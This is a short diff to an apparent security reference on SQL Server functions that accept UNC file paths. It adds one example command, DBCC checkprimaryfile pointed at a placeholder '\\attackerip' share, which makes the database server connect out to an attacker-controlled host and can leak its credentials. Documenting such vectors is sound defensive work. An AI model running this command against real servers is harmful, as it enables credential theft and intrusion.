@@ -68,6 +68,11 @@ Recommendation: Apply MS16-136. No patch available for SQL Server 2008 and prior
 
 Note: Almost every stored procedure/function listed below supports UNC file paths by design.
 
+**DBCC COMMAND**
+<pre>
+DBCC checkprimaryfile ('\\attackerip\file')
+</pre>
+
 **CREATE ASSEMBLY**
 <pre>
 -- Create assembly
